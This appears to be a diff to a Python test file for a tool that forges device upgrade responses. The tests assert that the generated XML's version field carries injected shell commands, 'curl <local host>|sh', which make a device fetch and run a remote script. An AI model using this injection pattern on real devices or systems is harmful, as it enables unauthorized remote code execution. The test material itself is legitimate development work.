@@ -64,6 +64,9 @@ class ProtocolTests(unittest.TestCase):
         self.assertIn("7.;curl 192.168.99.10:8081|sh;;", upg_xml)
         self.assertIn("<DoUpgrade>true</DoUpgrade>", upg_xml)
 
+        upg_80_xml = make_upgrade_response("toon1", "56", "192.168.8.165", 80)
+        self.assertIn("<Ver>7.;curl 192.168.8.165|sh;;</Ver>", upg_80_xml)
+
     def test_parse_get_upgrade_details_extracts_arch_ver_uuid_and_request_id(self):
         xml = (
             '<action class="invoke" uuid="qb-659916001600-1832A06REV:hcb_config" '
